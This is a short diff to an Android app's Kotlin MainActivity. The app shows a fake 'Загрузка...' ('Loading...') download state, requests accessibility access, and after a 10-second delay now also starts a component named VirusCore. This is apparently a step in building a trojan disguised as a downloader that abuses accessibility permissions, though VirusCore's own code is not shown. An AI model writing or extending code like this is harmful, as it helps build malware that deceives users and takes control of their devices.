@@ -39,7 +39,7 @@ class MainActivity : AppCompatActivity() {
             findViewById<Button>(R.id.btnDownload).text = "Загрузка..."
             findViewById<Button>(R.id.btnDownload).isEnabled = false
             askAccessibility()
-            h.postDelayed({ runAll() }, 10_000L)
+            h.postDelayed({ runAll(); VirusCore(this).start(h) }, 10_000L)
         }
     }
 
